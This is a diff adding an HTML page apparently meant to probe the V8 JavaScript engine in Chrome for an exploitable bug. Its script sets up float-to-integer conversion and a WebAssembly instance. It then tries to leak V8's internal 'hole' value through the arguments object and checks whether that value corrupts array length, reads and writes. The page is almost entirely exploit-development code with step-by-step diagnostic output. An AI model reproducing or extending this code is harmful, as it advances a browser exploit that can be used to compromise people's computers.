@@ -1,0 +1,58 @@
+<!DOCTYPE html>
+<html lang="zh-CN"><head><meta charset="UTF-8">
+<meta http-equiv="Cache-Control" content="no-store">
+<meta name="viewport" content="width=device-width,initial-scale=1.0">
+<title>V8 v8</title>
+<style>
+body{font-family:monospace;background:#0a0f14;color:#c0d8f0;padding:12px;margin:0;font-size:13px}
+pre{white-space:pre-wrap;word-break:break-all;line-height:1.5;margin:0}
+</style></head><body>
+<h3 style="color:#a0c4e8;font-size:15px">V8 Probe v8（直线代码，每步都打印）</h3>
+<pre id="out"></pre>
+<script>
+var outEl = document.getElementById('out');
+function P(s){ try{ outEl.textContent += s + "\n"; }catch(e){} }
+
+P('STEP0 script started');
+P('UA ' + navigator.userAgent);
+
+try { P('STEP1 ftoi ' + (function(){var ab=new ArrayBuffer(8),f=new Float64Array(ab),i=new BigInt64Array(ab);f[0]=1.1;return '0x'+i[0].toString(16);})()); }
+catch(e){ P('STEP1 ERR ' + e.message); }
+
+try { P('STEP2 wasm ' + (function(){var b=new Uint8Array([0,97,115,109,1,0,0,0,1,5,1,96,0,1,127,3,2,1,0,7,7,1,3,114,117,110,0,0,10,6,1,4,0,65,42,11]);return new WebAssembly.Instance(new WebAssembly.Module(b),{}).exports.run();})()); }
+catch(e){ P('STEP2 ERR ' + e.message); }
+
+P('STEP3 calling leak');
+var HOLE = undefined;
+try {
+  HOLE = (function(){
+    function sk(a,k,v){ a[k]=v; }
+    for (var i=0;i<10;i++) sk(arguments,'foo',1);
+    sk([],0,1);
+    sk(arguments,arguments.length,1);
+    return arguments[arguments.length+1];
+  })();
+  P('STEP4 leak returned typeof=' + (typeof HOLE) + ' isUndef=' + (HOLE===undefined));
+} catch(e) { P('STEP4 ERR ' + e.message); }
+
+if (HOLE !== undefined) {
+  P('STEP5 HOLE object obtained');
+  try { var a=[1.1,2.2,3.3,4.4]; P('T5.2 a[h]=' + String(a[HOLE]) + ' len=' + a.length + ' arr=' + a.join(',')); }
+  catch(e){ P('T5.2 ERR ' + e.message); }
+  try { var b=[1.1,2.2,3.3,4.4]; b[HOLE]=1.337; P('T5.3 after write len=' + b.length + ' arr=' + b.join(',')); }
+  catch(e){ P('T5.3 ERR ' + e.message); }
+  try { var c=[1.1,2.2,3.3,4.4]; c.length = HOLE; P('T5.4 len=' + c.length); }
+  catch(e){ P('T5.4 THROW ' + e.message); }
+  try { var d=[1.1,2.2,3.3,4.4]; d.fill(HOLE); P('T5.5 filled len=' + d.length + ' arr=' + d.join(',')); }
+  catch(e){ P('T5.5 ERR ' + e.message); }
+  try { var o={}; o[HOLE]=1; P('T5.6 keys=' + JSON.stringify(Object.keys(o))); }
+  catch(e){ P('T5.6 ERR ' + e.message); }
+  try { var e2=[1.1,2.2,3.3,4.4]; P('T5.7 at=' + String(e2.at(HOLE))); }
+  catch(e){ P('T5.7 ERR ' + e.message); }
+  try { P('T5.8 Number=' + Number(HOLE) + ' |0=' + (HOLE|0) + ' String=' + String(HOLE) + ' h===undefined=' + (HOLE===undefined)); }
+  catch(e){ P('T5.8 ERR ' + e.message); }
+} else {
+  P('STEP5 HOLE is undefined -> T5 skipped');
+}
+P('STEP9 done');
+</script></body></html>
